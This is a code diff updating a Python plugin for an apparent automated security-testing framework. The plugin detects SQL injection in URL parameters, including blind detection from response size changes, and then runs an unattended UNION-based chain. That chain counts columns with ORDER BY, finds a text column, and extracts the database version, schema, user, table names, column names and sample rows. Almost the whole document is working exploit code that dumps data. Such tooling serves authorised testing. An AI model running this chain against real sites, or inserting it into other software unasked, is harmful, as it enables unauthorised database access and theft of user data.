@@ -1,14 +1,16 @@
 """SQL injection, carried through to the data.
 
-The chain runs unattended: find the parameter that breaks, decide whether the
-quote is needed, count the columns with ORDER BY, build a UNION that renders,
-find the column that takes text, then pull version, schema name, user, table
-names, column names and a few rows. Everything lands in the evidence and in an
-artifact file, so the operator never opens a second tool.
+Two break signals are accepted: a database error, or a structural change that a
+closing payload reverses. The second matters because plenty of PHP endpoints
+swallow the driver error and only return a shorter page or a 500.
 
-The endpoint list is only a hint: when the crawl produced nothing, the target
-URL from the run configuration is used, because a full URL is worth testing even
-when nothing links to it.
+The chain then runs unattended: count the columns with ORDER BY, build a UNION
+that renders, find the column that takes text, then pull version, schema name,
+user, table names, column names and a few rows. Everything lands in the evidence
+and in an artifact file.
+
+The endpoint list is only a hint: when the crawl produced nothing, the target URL
+from the run configuration is used.
 """
 
 from __future__ import annotations
@@ -23,7 +25,6 @@ MAX_ENDPOINTS = 4
 MAX_PARAMS = 10
 MAX_COLUMNS = 12
 MAX_TABLES = 12
-MAX_COLUMNS_PER_TABLE = 15
 MAX_ROWS = 5
 
 MARKERS = (
@@ -50,6 +51,29 @@ def _marker(text: str) -> str:
         if marker in low:
             return marker
     return ""
+
+
+def _size(res) -> int:
+    body = getattr(res, "body", None)
+    if body:
+        return len(body)
+    return len(getattr(res, "text", "") or "")
+
+
+def _changed(base, other) -> bool:
+    if other.status >= 500 and base.status < 500:
+        return True
+    first, second = _size(base), _size(other)
+    if first < 200:
+        return False
+    return abs(second - first) > max(80, first * 0.25)
+
+
+def _restored(base, other) -> bool:
+    if other.status != base.status:
+        return False
+    first, second = _size(base), _size(other)
+    return abs(second - first) <= max(40, first * 0.10)
 
 
 def _rebuild(url: str, name: str, value: str) -> str:
@@ -87,7 +111,7 @@ class SqliDump(PocPlugin):
     id = "poc.sqli_dump"
     name = "SQL injection (extraction)"
     description = "Confirms the break, then reads version, schema, tables and rows."
-    version = "1.0.0"
+    version = "1.1.0"
     order = 42
     needs = ("crawl",)
 
@@ -101,8 +125,8 @@ class SqliDump(PocPlugin):
             found = self._break(ctx, url)
             if found is None:
                 continue
-            name, quote, base = found
-            self._exploit(ctx, url, name, quote, base)
+            name, quote, base, mode = found
+            self._exploit(ctx, url, name, quote, base, mode)
             return
 
         ctx.emit(
@@ -110,7 +134,8 @@ class SqliDump(PocPlugin):
             severity=Severity.INFO, status=Status.OBSERVED, confidence="low",
             category="poc.sqli", url=str(own or ""), method="GET",
             description="Every parameter of every candidate endpoint was tried "
-                        "with an opening quote and none produced a database error.",
+                        "with an opening quote and none produced a database error "
+                        "or a reversible change.",
             impact="Nothing to extract on these endpoints.",
             remediation="Add a parameter or a login if the surface is behind one.",
             cwe="CWE-89", owasp="A03:2021", tags=["sqli", "extraction"])
@@ -119,23 +144,38 @@ class SqliDump(PocPlugin):
 
     def _break(self, ctx: PocContext, url: str):
         base = ctx.http.get(url)
-        if base is None or base.blocked or base.error or ctx.is_soft(base):
+        if base is None or base.blocked or base.error or base.status >= 400:
             return None
         if _marker(base.text):
             return None
 
-        for name in [k for k, _ in parse_qsl(urlsplit(url).query,
-                                            keep_blank_values=True)][:MAX_PARAMS]:
+        names = [k for k, _ in parse_qsl(urlsplit(url).query,
+                                        keep_blank_values=True)][:MAX_PARAMS]
+        for name in names:
             original = _value(url, name)
             for quote in ("'", '"', ""):
                 broken = ctx.http.get(_rebuild(url, name, original + quote))
                 if broken is None or broken.blocked or broken.error:
                     continue
-                if not _marker(broken.text):
+
+                mode = ""
+                if _marker(broken.text):
+                    mode = "error"
+                elif _changed(base, broken):
+                    mode = "delta"
+                if not mode:
                     continue
-                healed = ctx.http.get(_rebuild(url, name, original + quote + "-- -"))
-                if healed is not None and not healed.error and not _marker(healed.text):
-                    return name, quote, base
+
+                healed = ctx.http.get(
+                    _rebuild(url, name, original + quote + "-- -"))
+                if healed is None or healed.error or healed.blocked:
+                    continue
+                if mode == "error":
+                    if _marker(healed.text):
+                        continue
+                elif not _restored(base, healed):
+                    continue
+                return name, quote, base, mode
         return None
 
     # -- extraction ------------------------------------------------------ #
@@ -145,15 +185,19 @@ class SqliDump(PocPlugin):
         payload = f"{original}{quote}{SPACE}AND 1=2{SPACE}UNION{SPACE}SELECT{SPACE}{select}-- -"
         return _rebuild(url, name, payload)
 
-    def _columns(self, ctx: PocContext, url: str, name: str,
-                 original: str, quote: str) -> int:
+    def _columns(self, ctx: PocContext, url: str, name: str, original: str,
+                 quote: str, base, mode: str) -> int:
         width = 0
         for count in range(1, MAX_COLUMNS + 1):
             probe = ctx.http.get(
                 _rebuild(url, name, f"{original}{quote}{SPACE}ORDER BY {count}-- -"))
             if probe is None or probe.error or probe.blocked:
                 break
-            if _marker(probe.text) or ctx.is_soft(probe):
+            if mode == "error":
+                good = not _marker(probe.text) and not ctx.is_soft(probe)
+            else:
+                good = _restored(base, probe)
+            if not good:
                 break
             width = count
         return width
@@ -167,7 +211,7 @@ class SqliDump(PocPlugin):
                                              ",".join(cells)))
             if probe is None or probe.error or probe.blocked:
                 continue
-            if SEP in probe.text and not _marker(probe.text):
+            if SEP in probe.text:
                 return index
         return -1
 
@@ -184,10 +228,21 @@ class SqliDump(PocPlugin):
         return values[0] if values else ""
 
     def _exploit(self, ctx: PocContext, url: str, name: str, quote: str,
-                 base) -> None:
+                 base, mode: str) -> None:
         original = _value(url, name)
-        width = self._columns(ctx, url, name, original, quote)
+        width = self._columns(ctx, url, name, original, quote, base, mode)
         if not width:
+            ctx.emit(
+                title=f"SQL injection in '{name}' but column count failed",
+                severity=Severity.HIGH, status=Status.LIKELY, confidence="medium",
+                category="poc.sqli", url=url, method="GET",
+                evidence=ctx.evidence_block(base, base),
+                description=f"Parameter '{name}' breaks with a quote ({mode} "
+                            f"signal) but ORDER BY found no column count.",
+                impact="The parameter reaches the query; extraction needs a "
+                       "manual column count.",
+                remediation="Use prepared statements.",
+                cwe="CWE-89", owasp="A03:2021", tags=["sqli", name])
             return
         index = self._text_column(ctx, url, name, original, quote, width)
         if index < 0:
@@ -205,9 +260,10 @@ class SqliDump(PocPlugin):
         tables = [item for item in tables_raw.split(",") if item.strip()][:MAX_TABLES]
 
         report = [f"parameter : {name}", f"quote     : {quote or 'none'}",
-                  f"columns   : {width}", f"text col  : {index}",
-                  f"version   : {version}", f"database  : {schema}",
-                  f"user      : {user}", f"tables    : {', '.join(tables)}", ""]
+                  f"signal    : {mode}", f"columns   : {width}",
+                  f"text col  : {index}", f"version   : {version}",
+                  f"database  : {schema}", f"user      : {user}",
+                  f"tables    : {', '.join(tables)}", ""]
 
         for table in tables[:3]:
             columns_raw = read(
@@ -240,11 +296,9 @@ class SqliDump(PocPlugin):
             evidence=ctx.evidence_block(base, base) + "\n\n=== extraction ===\n" + body,
             description=f"Parameter '{name}' is concatenated into the query. "
                         f"A UNION with {width} columns renders, and column "
-                        f"{index} returns text, so the result set is fully "
-                        f"readable through the page.",
+                        f"{index} returns text, so the result set is readable.",
             impact=f"Backend {version or 'database'} as {user or 'the app user'}, "
-                   f"schema {schema or '?'}, {len(tables)} table(s) listed. "
-                   f"Credentials and player data sit behind this.",
+                   f"schema {schema or '?'}, {len(tables)} table(s) listed.",
             remediation="Use prepared statements for every parameter and drop "
                         "the driver error output from production responses.",
             cwe="CWE-89", owasp="A03:2021", tags=["sqli", "union", "extraction"])
